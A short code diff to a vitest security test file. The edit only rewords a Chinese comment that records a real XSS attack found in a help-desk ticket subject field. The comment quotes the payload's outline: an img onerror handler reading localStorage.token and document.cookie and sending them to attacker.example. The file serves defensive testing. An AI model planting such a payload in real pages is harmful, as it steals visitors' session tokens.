@@ -4,7 +4,7 @@ import { fileURLToPath } from 'node:url'
 import { describe, expect, it } from 'vitest'
 
 // ---------------------------------------------------------------------------
-// XSS 注入面清点（2026-10-31，用户真实遇到的攻击：门户工单主题里塞
+// XSS 注入面清点（2026-10-31，用户真实遇到的攻击：用户端工单主题里塞
 // <img src=x onerror="...localStorage.token...document.cookie...attacker.example">
 // 把访客的令牌外带到攻击者站点）。
 //
